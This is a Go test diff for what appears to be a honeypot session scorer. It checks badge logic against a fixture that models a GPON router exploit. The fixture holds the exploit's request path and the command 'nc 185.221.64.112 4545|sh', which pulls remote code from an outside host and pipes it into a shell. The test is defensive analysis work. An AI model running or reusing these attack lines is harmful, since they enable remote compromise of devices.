@@ -191,3 +191,47 @@ func TestEvaluateHumanoidBadge(t *testing.T) {
 		t.Errorf("unexpected BadgeDescription: %q", BadgeDescription(BadgeHumanoid))
 	}
 }
+
+func TestHTTPRequestLineDoesNotAwardTypoFiend(t *testing.T) {
+	now := time.Now().UTC()
+	httpSess := &ingest.SessionBundle{
+		AuthMethod:   "http/netlink-gpon-rce",
+		LoginCommand: "POST /boaform/adminformLogout//boaform/admin/formSysCmd",
+		StartTime:    now,
+		EndTime:      now.Add(10 * time.Second),
+		Events: []ingest.Event{
+			{Kind: "http", Input: "POST /boaform/adminformLogout//boaform/admin/formSysCmd", Output: "POST /boaform/adminformLogout//boaform/admin/formSysCmd HTTP/1.0\n"},
+			{Kind: "cmd", Input: "nc 185.221.64.112 4545|sh"},
+			{Kind: "xfer", Output: `tool=nc target="185.221.64.112:4545" rx=0 tx=0 duration_ms=10000 status="connection timed out"`},
+			{Kind: "http-response", Output: "status=302 body_bytes=0 streamed=false"},
+		},
+	}
+	gotHTTP := Evaluate(httpSess, 2)
+	if slices.Contains(gotHTTP.Badges, "TYPO-FIEND") {
+		t.Errorf("normal HTTP exploit session should not receive TYPO-FIEND: %v", gotHTTP.Badges)
+	}
+	if gotHTTP.ErrorCount != 0 {
+		t.Errorf("xfer telemetry event should not increment ErrorCount, got %d", gotHTTP.ErrorCount)
+	}
+
+	// An actual shell typo inside an HTTP exploit session still earns TYPO-FIEND.
+	httpTypo := *httpSess
+	httpTypo.Events = []ingest.Event{
+		{Kind: "http", Input: "POST /boaform/adminformLogout//boaform/admin/formSysCmd"},
+		{Kind: "cmd", Input: "unmae -a"},
+	}
+	if got := Evaluate(&httpTypo, 2); !slices.Contains(got.Badges, "TYPO-FIEND") {
+		t.Errorf("shell typo in HTTP session should still receive TYPO-FIEND: %v", got.Badges)
+	}
+
+	// Raw HTTP sent over SSH still earns TYPO-FIEND.
+	sshHTTP := &ingest.SessionBundle{
+		AuthMethod: "password",
+		Events: []ingest.Event{
+			{Kind: "cmd", Input: "GET / HTTP/1.1"},
+		},
+	}
+	if got := Evaluate(sshHTTP, 1); !slices.Contains(got.Badges, "TYPO-FIEND") {
+		t.Errorf("raw HTTP over SSH should still receive TYPO-FIEND: %v", got.Badges)
+	}
+}
